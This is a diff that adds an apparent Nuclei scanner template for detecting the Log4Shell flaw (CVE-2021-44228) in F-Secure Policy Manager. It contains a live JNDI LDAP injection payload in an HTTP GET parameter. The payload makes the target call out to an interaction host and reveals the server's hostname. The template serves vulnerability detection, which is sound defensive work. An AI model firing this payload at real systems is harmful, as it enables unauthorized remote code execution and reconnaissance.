@@ -1,0 +1,37 @@
+id: f-secure-policymanager-log4j-rce
+info:
+  name: F-Secure Policy Manager - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - fsecure
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'GET /fsms/fsmsh.dll?FSMSCommand=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}
+    HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Referrer: {{RootURL}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
